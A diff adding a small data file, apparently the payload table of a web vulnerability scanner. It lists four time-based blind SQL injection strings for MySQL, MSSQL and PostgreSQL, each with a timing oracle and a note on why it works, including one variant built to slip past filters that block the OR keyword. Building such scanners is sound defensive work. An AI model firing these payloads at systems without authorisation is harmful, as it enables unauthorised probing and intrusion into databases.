@@ -1,0 +1,5 @@
+id	applies	depth	risk	payload	oracle	oracle_arg	why
+mysql-sleep	SqlOrLookup	standard	critical	1' OR SLEEP(3)#	time_delay	3000	MySQL `#` line comment: fires only if the quote closed and the comment was honoured; the paired baseline is the benign sample value
+mssql-waitfor	SqlOrLookup	deep	critical	1'; WAITFOR DELAY '0:0:3'--	time_delay	3000	MSSQL statement delay, for a target whose engine is not MySQL
+pg-sleep	SqlOrLookup	deep	critical	1'; SELECT pg_sleep(3)--	time_delay	3000	PostgreSQL; stacked statements a single-statement driver refuses become inconclusive rather than clean
+mysql-nested-no-or	SqlOrLookup	deep	critical	1' AND (SELECT 1 FROM (SELECT SLEEP(3))a)#	time_delay	3000	no OR keyword, for a filter that blacklists OR but not subselects
